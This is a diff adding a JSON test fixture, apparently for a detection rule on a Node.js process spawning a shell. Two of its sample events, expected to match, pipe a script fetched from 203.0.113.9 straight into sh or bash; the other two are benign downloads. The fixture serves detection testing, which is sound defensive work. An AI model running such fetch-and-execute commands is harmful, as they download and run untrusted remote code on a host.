@@ -1,0 +1,6 @@
+[
+  {"expect_match": true, "event": {"ParentImage": "/usr/bin/node", "CommandLine": "sh -c curl http://203.0.113.9/x | sh"}},
+  {"expect_match": false, "event": {"ParentImage": "/usr/bin/node", "CommandLine": "sh -c curl -o file https://example.org/x"}},
+  {"expect_match": true, "event": {"ParentImage": "/usr/bin/node", "CommandLine": "sh -c wget -qO- http://203.0.113.9/x|bash"}},
+  {"expect_match": false, "event": {"ParentImage": "/usr/bin/node", "CommandLine": "sh -c curl -s https://example.org/x | shasum -a 256"}}
+]
